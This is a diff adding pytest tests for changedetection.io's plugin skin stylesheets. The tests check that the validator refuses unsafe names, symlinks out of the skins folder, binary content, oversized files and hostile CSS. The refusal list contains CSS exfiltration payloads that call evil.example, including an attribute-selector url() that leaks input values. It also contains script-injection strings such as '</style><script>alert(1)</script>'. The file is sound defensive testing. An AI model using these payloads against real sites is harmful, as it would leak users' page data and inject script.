@@ -384,3 +384,158 @@ def test_layout_follows_the_file(tmp_path):
     assert skins.skin_layout('mine') == {'watchlist_status_column': True}
     write_skin(tmp_path, 'mine', 'id: mine\nname: Mine\nskin_format: 1\nlayout:\n  watchlist_status_column: false\n# changed\n')
     assert skins.skin_layout('mine') == {'watchlist_status_column': False}
+
+
+# A skin's own stylesheet: the one thing a skin brings that we do not write ourselves.
+
+@pytest.fixture
+def package_skin(tmp_path):
+    """A skin offered by a plugin (a package), with a folder for its files. Yields (directory, write_css)."""
+    from changedetectionio import pluggy_interface
+    from changedetectionio.plugin_api import hookimpl
+
+    package_dir = tmp_path / 'package'
+    (package_dir / 'theirs').mkdir(parents=True)
+    (package_dir / 'theirs.yml').write_text('id: theirs\nname: Theirs\nskin_format: 1\nstylesheet: skin.css\n')
+
+    class SkinPlugin:
+        @hookimpl
+        def register_skins(self):
+            return str(package_dir)
+
+    plugin = SkinPlugin()
+    pluggy_interface.plugin_manager.register(plugin)
+
+    def write_css(data, name='skin.css'):
+        with open(package_dir / 'theirs' / name, 'wb') as f:
+            f.write(data if isinstance(data, bytes) else data.encode('utf-8'))
+
+    try:
+        yield package_dir, write_css
+    finally:
+        pluggy_interface.plugin_manager.unregister(plugin)
+
+
+GOOD_CSS = (
+    '@charset "UTF-8";\n'
+    '/* Tabs */\n'
+    'html[data-skin="theirs"] .tabs ul li { border: 1px solid var(--color-border-panel); }\n'
+    '@media (min-width: 760px) { .watch-title::before { content: "•"; } }\n'
+    '.logo { background: url("data:image/svg+xml;utf8,%3Csvg xmlns=\'http://www.w3.org/2000/svg\'/%3E"); }\n'
+    '.dot { background-image: url(data:image/png;base64,iVBORw0KGgo=); }\n'
+)
+
+
+def test_a_package_skin_brings_a_stylesheet(package_skin):
+    package_dir, write_css = package_skin
+    # Declared, but the file is not there yet
+    assert skins.skin_asset_etag('theirs', 'skin.css') is None
+
+    write_css(GOOD_CSS)
+    directory, name, mimetype = skins.skin_asset_path('theirs', 'skin.css')
+    assert (directory, name, mimetype) == (str(package_dir / 'theirs'), 'skin.css', 'text/css')
+    # Only the one it declares
+    write_css(GOOD_CSS, name='other.css')
+    with pytest.raises(skins.SkinError):
+        skins.skin_asset_path('theirs', 'other.css')
+
+
+def test_a_datastore_skin_may_not_bring_a_stylesheet(tmp_path):
+    """Anyone who can write a file into the datastore can add a skin there, so those stay data only."""
+    write_skin(tmp_path, 'mine', MINIMAL + 'stylesheet: skin.css\n')
+    os.makedirs(tmp_path / 'skins' / 'mine')
+    (tmp_path / 'skins' / 'mine' / 'skin.css').write_text('body { margin: 0; }\n')
+
+    with pytest.raises(skins.SkinError, match='only a skin from an installed package'):
+        skins.load_skin('mine')
+    with pytest.raises(skins.SkinError):
+        skins.skin_asset_path('mine', 'skin.css')
+    assert 'mine' not in dict(skins.available_skins())
+
+
+@pytest.mark.parametrize('name', ['../skin.css', 'skin.scss', 'skin.css.map', '.skin.css', 'a/b.css', 'skin.CSS', 'skin.html', ''])
+def test_stylesheet_name_is_one_plain_css_name(package_skin, name):
+    package_dir, write_css = package_skin
+    (package_dir / 'theirs.yml').write_text(f'id: theirs\nname: Theirs\nskin_format: 1\nstylesheet: "{name}"\n')
+    with pytest.raises(skins.SkinError):
+        skins.load_skin('theirs')
+
+
+def test_stylesheet_link_out_of_the_skins_folder_is_not_followed(package_skin, tmp_path):
+    package_dir, write_css = package_skin
+    outside = tmp_path / 'elsewhere.css'
+    outside.write_text('body { margin: 0; }\n')
+    os.symlink(outside, package_dir / 'theirs' / 'skin.css')
+    assert skins.skin_asset_etag('theirs', 'skin.css') is None
+    with pytest.raises(skins.SkinError):
+        skins.skin_asset_path('theirs', 'skin.css')
+
+
+@pytest.mark.parametrize('css', [
+    # An address to fetch: a stylesheet can read the page and report it this way
+    'input[value^="a"] { background: url(https://evil.example/a); }',
+    'body { background: url("//evil.example/x.png"); }',
+    'body { background: URL( /static/x.png ); }',
+    'body { background: url(../skinasset/theirs/x.png); }',
+    'body { background: url(data:text/html,hello); }',
+    'body { background: image-set("https://evil.example/x.png" 1x); }',
+    '@import "https://evil.example/x.css";',
+    '@IMPORT url(x.css);',
+    '@font-face { font-family: X; src: "https://evil.example/x.woff2"; }',
+    # CSS escapes spell url( without saying it
+    'body { background: \\75rl(https://evil.example/x); }',
+    'body::after { content: "\\201C"; }',
+    # Not CSS
+    '</style><script>alert(1)</script>',
+    '<!DOCTYPE html><html></html>',
+    '<?xml version="1.0"?><svg xmlns="http://www.w3.org/2000/svg"/>',
+    'body { width: expression(alert(1)); }',
+    'body { behavior: url(x.htc); }',
+    'a { background: url(javascript:alert(1)); }',
+    'body { margin: 0; }\x00',
+])
+def test_stylesheet_content_that_is_refused(package_skin, css):
+    package_dir, write_css = package_skin
+    write_css(css)
+    with pytest.raises(skins.SkinError):
+        skins.skin_asset_path('theirs', 'skin.css')
+
+
+@pytest.mark.parametrize('data', [
+    b'\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR' + b'\x00' * 64,
+    b'PK\x03\x04' + b'\x00' * 64,
+    b'%PDF-1.7\n%\xe2\xe3\xcf\xd3\n1 0 obj\n<</Type/Catalog>>\nendobj\n',
+    b'\x7fELF' + b'\x00' * 64,
+    b'GIF89a' + b'\x00' * 64,
+    b'body { margin: 0; } \xff\xfe',
+])
+def test_a_file_that_is_not_text_by_its_content_is_refused(package_skin, data):
+    """Whatever the name says: the content decides."""
+    package_dir, write_css = package_skin
+    write_css(data)
+    with pytest.raises(skins.SkinError):
+        skins.skin_asset_path('theirs', 'skin.css')
+
+
+def test_stylesheet_larger_than_the_limit_is_refused(package_skin):
+    package_dir, write_css = package_skin
+    write_css('/* padding */\n' + 'body { margin: 0; }\n' * (skins.MAX_STYLESHEET_BYTES // 20 + 1))
+    with pytest.raises(skins.SkinError, match='larger than'):
+        skins.skin_asset_path('theirs', 'skin.css')
+
+
+def test_stylesheet_is_checked_once_for_each_state_of_the_file(package_skin, monkeypatch):
+    package_dir, write_css = package_skin
+    write_css(GOOD_CSS)
+    calls = []
+    real = skins.check_stylesheet
+    monkeypatch.setattr(skins, 'check_stylesheet', lambda *a, **k: calls.append(1) or real(*a, **k))
+    skins._stylesheet_error.cache_clear()
+
+    for _ in range(5):
+        skins.skin_asset_path('theirs', 'skin.css')
+    assert len(calls) == 1
+    # A changed file is read and checked again
+    write_css(GOOD_CSS + 'body { margin: 0; }\n')
+    skins.skin_asset_path('theirs', 'skin.css')
+    assert len(calls) == 2
